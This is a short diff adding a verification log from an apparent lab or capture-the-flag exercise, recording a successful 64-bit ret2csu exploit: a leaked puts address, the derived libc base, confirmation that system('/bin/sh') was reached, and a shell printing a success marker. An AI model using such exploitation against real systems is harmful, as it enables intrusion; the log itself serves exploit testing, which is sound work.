@@ -1,0 +1,14 @@
+== ret2csu (64-bit) verification ==
+
+leaked puts = 0x7fffb7e47690
+libc base   = 0x7fffb7dd8000
+system('/bin/sh') reached = True
+marker in output          = True
+errors                    = []
+
+bye~
+·v···
+bye~
+/bin/sh: 0: can't access tty; job control turned off
+$ PWNED_ret2csu
+
